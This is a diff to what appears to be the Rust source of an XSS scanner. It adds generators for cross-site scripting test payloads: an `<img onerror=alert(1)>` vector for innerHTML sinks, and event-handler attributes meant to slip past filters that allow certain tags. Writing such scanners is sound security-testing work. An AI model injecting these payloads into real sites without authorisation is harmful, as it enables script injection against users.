@@ -666,6 +666,27 @@ pub(crate) fn constrained_payloads(
         .collect()
 }
 
+/// For markup that a script writes to `innerHTML`, where neither a `<script>` nor
+/// an `<svg onload>` runs.
+pub(crate) fn inner_html_payload() -> String {
+    crate::scanning::markers::fill_markers("<img src=x onerror=alert(1) class={CLASS}>")
+}
+
+/// Payloads for `tag`, an element that the filter lets through as it is.
+///
+/// The tag stays open: after a `<select>`, which gives what is in it no events,
+/// the browser opens a `<b>` or `<a>` that nobody closed again.
+pub(crate) fn allowed_tag_payloads(tag: &str) -> Vec<String> {
+    [
+        "style=content-visibility:auto oncontentvisibilityautostatechange=alert(1) class={CLASS}",
+        "onmouseover=alert(1) class={CLASS}",
+        "onmouseover=\"alert`1`\" id=\"{ID}\"",
+    ]
+    .iter()
+    .map(|attrs| crate::scanning::markers::fill_markers(&format!("<{tag} {attrs}>x")))
+    .collect()
+}
+
 /// Leading-window ("positional") filter bypass payloads.
 ///
 /// Some server-side filters entity-encode or strip only a fixed *leading window*
